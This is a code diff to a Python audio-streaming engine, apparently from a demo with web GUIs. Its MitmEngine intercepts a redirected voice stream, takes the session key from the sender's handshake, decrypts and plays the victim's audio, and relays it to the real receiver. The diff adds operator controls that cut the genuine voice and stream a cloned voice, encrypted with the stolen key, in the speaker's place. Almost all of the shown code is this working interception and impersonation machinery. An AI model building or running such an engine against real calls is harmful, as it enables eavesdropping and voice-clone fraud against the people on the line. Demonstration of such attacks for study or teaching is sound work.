@@ -3,8 +3,8 @@ live_engine.py  —  threaded audio-streaming engines behind the live GUIs.
 
 Audio I/O is native (sounddevice → the laptop's mic/speaker). Each engine runs
 its socket work in a background thread, exposes simple flags the GUI toggles
-(decrypt, active) and live status (level, state, stolen key). The Streamlit GUIs
-just read/flip these — they never touch audio directly.
+(decrypt, cut, injecting) and live status (level, state, stolen key). The
+Streamlit GUIs just read/flip these — they never touch audio directly.
 """
 import math
 import queue
@@ -118,6 +118,12 @@ class _Base:
             except Exception:
                 pass
             self._srv = None
+        # Wait briefly for the worker to leave its read loop. Without this, an
+        # immediate Stop → Start could let the OLD thread's `finally` set
+        # running=False after the NEW thread has already started.
+        t = self._thread
+        if t is not None and t.is_alive() and t is not threading.current_thread():
+            t.join(timeout=3.0)
 
     def _run(self):
         raise NotImplementedError
@@ -268,15 +274,31 @@ class ReceiverEngine(_Base, _PlaybackMixin):
             self.state = "stopped"; self.running = False; self.level = 0.0
 
 
+# ---------------------------------------------------------------------------
 class MitmEngine(_Base, _PlaybackMixin):
+    """Intercept the live stream, eavesdrop, relay and/or replace the voice.
+
+    Two explicit switches decide what the *receiver* hears:
+
+      * ``cut``       — when True the sender's real frames are NOT relayed
+      * ``injecting`` — when True the pre-loaded clone is streamed instead
+
+    Passive operation is the default (``cut=False, injecting=False``): the real
+    stream is relayed unchanged while the MITM decrypts it locally. The GUI cuts
+    first, then starts injection, so the operator can pause on silence or restore
+    the genuine voice at any moment.
+    """
+
     def __init__(self, receiver_ip, listen=12348, receiver_port=12348, clone_path=None):
         super().__init__()
         self.receiver_ip = receiver_ip
         self.listen = int(listen)
         self.receiver_port = int(receiver_port)
         self.clone_path = clone_path
-        self.decrypt = False
-        self.active = False
+        self.mode = "passive"             # UI choice: "passive" | "active" (informational)
+        self.decrypt = False              # eavesdrop: play clear instead of noise
+        self.cut = False                  # stop relaying the sender's real voice
+        self.injecting = False            # stream the clone in the sender's place
         self.stolen_key = ""
         self.cipher_name = ""
         self.sender_ip = ""
@@ -284,15 +306,92 @@ class MitmEngine(_Base, _PlaybackMixin):
         self.relay_ok = False
         self.audio_ok = True
         self.frames_seen = 0
+        self.frames_relayed = 0
+        self.frames_injected = 0
         self._clone_frames = None
+        self._send_lock = threading.Lock()
+        self._conn = None
+        self._fwd = None
 
+    # --- operator controls (called by the GUI) -----------------------------
+    def set_mode(self, mode):
+        """Remember the chosen passive/active mode. This does NOT cut anything."""
+        if mode is None:
+            return self.mode
+        self.mode = "active" if str(mode).strip().lower().startswith("a") else "passive"
+        return self.mode
+
+    def cut_channel(self):
+        """Cut the real voice: stop relaying the sender to the receiver."""
+        self.cut = True
+        self.injecting = False
+
+    def restore_channel(self):
+        """Heal the channel: relay the sender's real voice again (passive)."""
+        self.cut = False
+        self.injecting = False
+
+    def start_injection(self):
+        """Cut the channel and stream the loaded clone in the sender's place."""
+        if not self._clone_frames:
+            raise RuntimeError("no cloned voice loaded — upload, record or load the sample first")
+        self.cut = True
+        self.injecting = True
+
+    def stop_injection(self):
+        """Stop the clone but keep the channel cut (receiver hears silence)."""
+        self.injecting = False
+
+    @property
+    def active(self):
+        """Compatibility shortcut: True when the clone is replacing the sender."""
+        return self.cut and self.injecting
+
+    @active.setter
+    def active(self, value):
+        """Legacy setter: active=True cuts + injects, active=False restores relay."""
+        if value:
+            self.cut = True
+            self.injecting = True
+        else:
+            self.cut = False
+            self.injecting = False
+
+    def stop(self):
+        """Stop the engine and unblock a thread stuck reading the socket."""
+        self.cut = False
+        self.injecting = False
+        # close the data sockets FIRST so the worker exits its blocking read,
+        # then let the base class close the listener and join the thread.
+        for sock in (self._conn, self._fwd):
+            try:
+                if sock is not None:
+                    sock.close()
+            except Exception:
+                pass
+        self._conn = None
+        self._fwd = None
+        super().stop()
+
+    # --- clone -------------------------------------------------------------
     def load_clone(self, path):
-        self._clone_frames = sp.pcm_to_frames(sp.wav_to_pcm16_mono(path))
+        frames = sp.pcm_to_frames(sp.wav_to_pcm16_mono(path))
+        self._clone_frames = frames
         self.clone_path = path
-        return len(self._clone_frames)
+        self.frames_injected = 0
+        return len(frames)
 
+    # --- engine thread -----------------------------------------------------
     def _run(self):
         try:
+            self.stolen_key = ""
+            self.cipher_name = ""
+            self.sender_ip = ""
+            self.relay_target = ""
+            self.relay_ok = False
+            self.frames_seen = 0
+            self.frames_relayed = 0
+            self.frames_injected = 0
             if self.clone_path and self._clone_frames is None:
                 try:
                     self.load_clone(self.clone_path)
@@ -310,6 +409,7 @@ class MitmEngine(_Base, _PlaybackMixin):
                     break           # socket closed by stop()
             if conn is None:
                 return
+            self._conn = conn
             self.sender_ip = addr[0]
 
             # If iptables REDIRECT brought this connection here, recover the REAL
@@ -332,9 +432,11 @@ class MitmEngine(_Base, _PlaybackMixin):
 
             # connect onward to the real receiver (so the victim still works)
             self.relay_target = f"{self.receiver_ip}:{self.receiver_port}"
+            fwd = None
             try:
                 fwd = socket.create_connection((self.receiver_ip, self.receiver_port), timeout=10)
                 sp.send_handshake(fwd, key, cipher, hs["rate"], hs["channels"])
+                self._fwd = fwd
                 self.relay_ok = True
             except Exception as exc:
                 self.error = (f"intercepted OK, but relay to {self.relay_target} failed "
@@ -350,18 +452,28 @@ class MitmEngine(_Base, _PlaybackMixin):
             except Exception:
                 self.audio_ok = False
 
-            # clone streamer thread (paced)
+            # clone streamer thread (paced to real time). It only writes while the
+            # operator has BOTH cut the real voice and pressed "start clone".
             def clone_streamer():
-                idx = 0; dt = sp.BLOCK / sp.SAMPLE_RATE
+                idx = 0
+                dt = sp.BLOCK / sp.SAMPLE_RATE
+                next_send = time.monotonic()
                 while self.running:
-                    if self.active and fwd is not None and self._clone_frames:
+                    frames = self._clone_frames
+                    if self.injecting and self.cut and fwd is not None and frames:
                         try:
-                            sp.send_frame(fwd, key, self._clone_frames[idx % len(self._clone_frames)], cipher)
+                            with self._send_lock:
+                                sp.send_frame(fwd, key, frames[idx % len(frames)], cipher)
+                            self.frames_injected += 1
                         except Exception:
                             pass
-                        idx += 1; time.sleep(dt)
+                        idx += 1
+                        next_send += dt
+                        time.sleep(max(0.0, next_send - time.monotonic()))
                     else:
-                        idx = 0; time.sleep(0.05)
+                        idx = 0
+                        next_send = time.monotonic()
+                        time.sleep(0.05)
             threading.Thread(target=clone_streamer, daemon=True).start()
 
             while self.running:
@@ -378,9 +490,13 @@ class MitmEngine(_Base, _PlaybackMixin):
                 else:
                     pcm = ct
                 self._play(pcm)
-                if fwd is not None and not self.active:
+                # PASSIVE: relay the real frames unchanged. ACTIVE/CUT: the clone
+                # thread owns the forward socket instead, so nothing real leaks.
+                if fwd is not None and not self.cut:
                     try:
-                        sp.send_raw_frame(fwd, nonce, tag, ct)
+                        with self._send_lock:
+                            sp.send_raw_frame(fwd, nonce, tag, ct)
+                        self.frames_relayed += 1
                     except Exception as exc:
                         self.error = f"relay dropped: {exc}"
             if out is not None:
@@ -392,8 +508,16 @@ class MitmEngine(_Base, _PlaybackMixin):
             if fwd is not None:
                 sp.end_stream(fwd); fwd.close()
         except Exception as exc:
-            self.error = str(exc)
+            if self.running:
+                self.error = str(exc)
         finally:
+            for sock in (self._conn, self._fwd):
+                try:
+                    if sock is not None:
+                        sock.close()
+                except Exception:
+                    pass
+            self._conn = self._fwd = None
             if self._srv is not None:
                 try:
                     self._srv.close()
